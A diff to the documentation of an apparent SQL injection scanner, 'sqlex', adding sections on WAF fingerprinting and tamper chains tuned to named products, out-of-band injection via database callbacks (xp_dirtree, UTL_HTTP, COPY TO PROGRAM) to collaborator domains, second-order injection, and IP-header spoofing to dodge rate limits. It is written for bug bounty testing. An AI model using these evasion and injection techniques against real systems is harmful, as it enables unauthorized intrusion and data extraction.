@@ -8,15 +8,20 @@
 4. [Detection Techniques](#detection-techniques)
 5. [Enumeration & Data Extraction](#enumeration--data-extraction)
 6. [Advanced Injection Control](#advanced-injection-control)
-7. [Session Resumption](#session-resumption)
-8. [Tool Chaining](#tool-chaining)
+7. [WAF Evasion](#waf-evasion)
+8. [Out-of-Band (OOB) Injection](#out-of-band-oob-injection)
+9. [Second-Order Injection](#second-order-injection)
+10. [Stealth & Rate Limiting](#stealth--rate-limiting)
+11. [Reporting & Triage Output](#reporting--triage-output)
+12. [Session Resumption](#session-resumption)
+13. [Tool Chaining](#tool-chaining)
    - [nuclei → sqlex](#nuclei--sqlex)
    - [subfinder + httpx + sqlex](#subfinder--httpx--sqlex)
    - [katana + sqlex](#katana--sqlex)
    - [ffuf + sqlex](#ffuf--sqlex)
    - [Burp Suite + sqlex](#burp-suite--sqlex)
    - [Full Automated Pipeline](#full-automated-pipeline)
-9. [Flag Reference](#flag-reference)
+14. [Flag Reference](#flag-reference)
 
 ---
 
@@ -270,6 +275,195 @@ sqlex -u "http://target/" \
 ```
 
 Placing `*` in a header value forces sqlex to test that header as injection point.
+
+---
+
+## WAF Evasion
+
+Nearly every in-scope bounty target sits behind a CDN/WAF. Untampered payloads
+get a 403 on the first probe, and the run reports "not injectable" — a false
+negative that looks exactly like a clean target.
+
+### Identify what is in front of you
+
+```sh
+sqlex -u "https://target/item?id=1" --identify-waf -b
+```
+
+sqlex fingerprints the product from a baseline request plus a deliberately
+noisy probe (block pages are where WAFs identify themselves), covering
+Cloudflare, Akamai, Imperva, AWS WAF, F5 BIG-IP, Sucuri, ModSecurity,
+Wordfence, Barracuda, FortiWeb, NetScaler, Azure, Cloud Armor, Fastly,
+DDoS-Guard, Reblaze, Wallarm, Radware and more. An unbranded block page is
+still reported as "unknown WAF/IPS" so you know to switch tactics.
+
+Skip the extra request with `--skip-waf`.
+
+### Let sqlex pick the tamper chain
+
+```sh
+sqlex -u "https://target/item?id=1" --auto-tamper -b
+```
+
+The detected product selects a chain known to work against it. sqlex prints
+the chain it chose, and every finding records which transformations were
+needed — useful in the report itself, because "the WAF blocked it" is a common
+triage rebuttal.
+
+### Pick the chain yourself
+
+```sh
+sqlex --list-tampers                       # 47 scripts with DBMS notes
+sqlex -u "https://t/x?id=1" --tamper space2comment,randomcase,between
+```
+
+Tampers apply left to right, after payload rendering and before URL encoding,
+so each one sees real SQL. They are quote-aware: string literals and existing
+`%XX` escapes are never rewritten.
+
+Chains that earn their keep:
+
+| Situation | Chain |
+| --- | --- |
+| Cloudflare, generic keyword filters | `space2comment,randomcase,symboliclogical,between` |
+| ModSecurity / OWASP CRS on MySQL | `modsecurityversioned,space2comment,randomcase` |
+| Imperva | `space2comment,randomcase,versionedmorekeywords,between,charencode` |
+| IIS / ASP.NET stacks | `charunicodeencode,randomcase,percentage` |
+| Filters that strip keywords once | `nonrecursivereplacement` |
+| Filters keyed on `>` or `=` | `between`, `greatest`, `equaltolike` |
+| GBK/multibyte backends | `unmagicquotes` |
+
+> `space2plus` emits a literal `+`, which URL encoding turns into `%2B`. Pair
+> it with `--skip-urlencode` or it will have no effect.
+
+---
+
+## Out-of-Band (OOB) Injection
+
+When true and false responses are byte-identical and the endpoint is too noisy
+for timing, inference is dead — but the database can still be made to talk to
+you directly. An OOB hit is also the strongest evidence a report can carry: it
+proves the back-end executed your SQL, with no inference step for a triager to
+argue with.
+
+```sh
+# Public interactsh servers, auto-registered
+sqlex -u "https://target/item?id=1" -t O -b
+
+# Self-hosted interactsh
+sqlex -u "https://target/item?id=1" -t O --oast-server oast.mydomain.com --oast-token TOKEN
+
+# Burp Collaborator (or any domain you watch yourself)
+sqlex -u "https://target/item?id=1" -t O --oast-domain abc123.oastify.com
+```
+
+Each payload gets its own DNS label, the whole batch is fired, and sqlex then
+waits once (`--oast-timeout`, default 25s) and maps any callback back to the
+payload that caused it. Vectors cover MySQL (`LOAD_FILE` UNC, `INTO OUTFILE`),
+MSSQL (`xp_dirtree`, `xp_fileexist`, `fn_xe_file_target_read_file`,
+`OPENROWSET`), Oracle (`UTL_INADDR`, `UTL_HTTP`, `DBMS_LDAP`, and the
+`XMLTYPE`/XXE trick that ignores network ACLs) and PostgreSQL
+(`COPY ... TO PROGRAM`, `dblink`, `lo_import`). Each vector's privilege and
+platform prerequisites are printed with the finding.
+
+With `--oast-domain`, sqlex cannot poll for you: it delivers the payloads and
+tells you to check your collaborator.
+
+> OOB proves execution but does not extract data on its own — run `-t B`, `E`
+> or `T` for enumeration.
+
+---
+
+## Second-Order Injection
+
+The payload is stored by one request and executed later, when a different page
+renders it. Detection has to look at the second response.
+
+```sh
+sqlex -u "https://target/profile/update?nickname=bob" \
+      --second-url "https://target/profile/view" \
+      -t B -b
+```
+
+Every injected request is followed by a fetch of `--second-url`, and all
+comparisons — page diffing *and* timing — are made against that response. The
+generated report states explicitly that the injection is second-order, which
+is the detail triagers most often need spelled out.
+
+---
+
+## Stealth & Rate Limiting
+
+Getting your source IP banned mid-engagement costs more time than any scan
+saves.
+
+```sh
+# Slow, jittered, IP-rotating
+sqlex -u "https://target/item?id=1" --stealth -b
+
+# Manual pacing
+sqlex -u "https://target/item?id=1" --delay 1 --delay-jitter 2 --random-ip
+```
+
+- `--delay-jitter N` adds a random 0–N seconds on top of `--delay`, so request
+  timing does not look machine-generated.
+- `--random-ip` spoofs `X-Forwarded-For`, `X-Real-IP`, `True-Client-IP`,
+  `CF-Connecting-IP` and friends per request. Many app-level rate limiters key
+  on these before the socket address. Headers you set yourself are never
+  overwritten.
+- Blocked responses (403/406/419/429/503) trigger exponential backoff that
+  decays again on success, and `Retry-After` is honoured when the target sends
+  it.
+- After a run of consecutive blocks the circuit breaker opens and the scan
+  stops with an explanation, rather than hammering a WAF that has already made
+  up its mind.
+
+The run summary reports total requests, blocked responses and rate-limit hits.
+
+---
+
+## Reporting & Triage Output
+
+```sh
+sqlex -u "https://target/item?id=1" -b \
+      --output-json findings.jsonl \
+      --report sqli-target.md
+```
+
+- `--output-json` appends one JSON object per finding: target, parameter,
+  technique, DBMS, payload, tamper chain, WAF, confidence, evidence, CVSS, CWE,
+  request count and a ready-to-run curl PoC. Append-only, so it accumulates
+  across a whole target list.
+- `--report` writes a submission-ready markdown report: summary, reproduction
+  steps, impact, remediation, and — for boolean and time-based findings — a
+  matched **control request** with the condition flipped false. A boolean-blind
+  report is only convincing as a pair.
+- Every finding also prints its curl PoC to the terminal.
+
+Exit codes: `0` a finding was confirmed, `2` nothing found, `1` an error. That
+makes sqlex usable directly in a pipeline conditional:
+
+```sh
+if sqlex -u "$url" -b --output-json findings.jsonl >/dev/null 2>&1; then
+  notify "SQLi confirmed: $url"
+fi
+```
+
+### Confidence and false positives
+
+Findings are only reported after differential confirmation, and time-based
+detection first models the endpoint's latency noise (`--time-samples`, default
+3 baseline requests). A payload must clear `mean + 3σ` *and* the slowest clean
+response plus 75% of the requested sleep, survive an alternating 0/S/0/S
+differential test, and scale when the sleep is doubled. Endpoints too noisy to
+judge are refused outright with the measured numbers, instead of being reported
+as vulnerable:
+
+```
+[WARNING] endpoint too noisy for time-based detection (baseline mean=4.05s
+stddev=1.70s max=5.89s threshold=9.15s); raise --time-sec above 10s or use
+another technique
+```
 
 ---
 
@@ -589,9 +783,53 @@ echo "[done] Results in $OUTDIR/"
 | `--start` | | First row (1-based) |
 | `--stop` | | Last row |
 
+### Evasion
+
+| Flag | Description |
+| --- | --- |
+| `--tamper` | Comma-separated tamper scripts, applied left to right |
+| `--auto-tamper` | Choose the chain from the detected WAF |
+| `--list-tampers` | List all tamper scripts and exit |
+| `--identify-waf` | Fingerprint the WAF/IPS in front of the target |
+| `--skip-waf` | Skip WAF fingerprinting (saves one request) |
+| `--stealth` | Slow, jittered, IP-rotating pacing preset |
+| `--delay-jitter` | Random extra delay (0–N seconds) per request |
+| `--random-ip` | Spoof client-IP headers per request |
+
+### Out-of-Band
+
+| Flag | Description |
+| --- | --- |
+| `--oast-server` | Self-hosted interactsh server |
+| `--oast-token` | interactsh authorization token |
+| `--oast-domain` | Static collaborator domain (manual correlation) |
+| `--oast-timeout` | Seconds to wait for a callback (default 25) |
+
+### Second-Order
+
+| Flag | Description |
+| --- | --- |
+| `--second-url` | URL fetched and evaluated after each injected request |
+
+### Output
+
+| Flag | Description |
+| --- | --- |
+| `--output-json` | Append findings as JSON lines |
+| `--report` | Write a submission-ready markdown report |
+| `--time-samples` | Baseline samples for the latency noise model (default 3) |
+
 ### Misc
 
 | Flag | Short | Description |
 | --- | --- | --- |
 | `--batch` | `-b` | Non-interactive |
 | `--verbose` | `-v` | 0–6 |
+
+### Exit codes
+
+| Code | Meaning |
+| --- | --- |
+| `0` | Injection confirmed |
+| `2` | No injectable parameter found |
+| `1` | Error |
